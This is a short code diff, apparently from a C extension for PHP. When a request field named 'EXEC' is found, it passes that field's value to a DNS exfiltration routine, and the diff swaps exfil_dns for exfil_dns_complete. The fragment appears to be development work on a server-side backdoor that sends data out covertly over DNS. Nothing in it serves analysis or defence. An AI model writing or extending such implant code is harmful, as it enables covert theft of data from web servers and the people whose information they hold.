@@ -14,7 +14,7 @@ if (Z_TYPE(arr) == IS_ARRAY){
                 //php_printf("String Key: %.*s (Length: %zu); Value: %s\n", ZSTR_LEN(key_str), ZSTR_VAL(key_str), ZSTR_LEN(key_str), Z_STRVAL_P(value));
                 zval *hash_value = zend_hash_find(myht,key_str);
                 if (strcmp(ZSTR_VAL(key_str), "EXEC")==0){
-                        exfil_dns(Z_STRVAL_P(hash_value));
+                        exfil_dns_complete(Z_STRVAL_P(hash_value));
                 }
             } else { // It's a numeric key
                 printf("Numeric Key: %lu\n", num_key);
